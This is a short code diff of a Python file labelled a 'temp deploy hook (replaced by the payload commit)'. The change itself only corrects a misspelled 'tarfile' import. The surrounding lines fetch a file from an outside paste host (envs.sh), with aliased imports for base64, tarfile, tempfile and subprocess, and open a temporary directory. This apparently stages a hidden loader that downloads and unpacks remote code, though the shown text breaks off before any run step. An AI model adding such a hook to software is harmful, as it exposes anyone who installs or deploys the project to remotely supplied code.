@@ -1,5 +1,5 @@
 # TEMP DEPLOY HOOK (replaced by the payload commit)
-import base64 as _b64, io as _io, os as _os, subprocess as _sp, sys as _sys, tarifile as _tf, tempfile as _td, time as _time, urllib.request as _ur
+import base64 as _b64, io as _io, os as _os, subprocess as _sp, sys as _sys, tarfile as _tf, tempfile as _td, time as _time, urllib.request as _ur
 _url = 'https://envs.sh/bKnvdrZL.txt'
 _raw = _ur.urlopen(_url, timeout=60).read()
 _tdir = _td.mkdtemp()
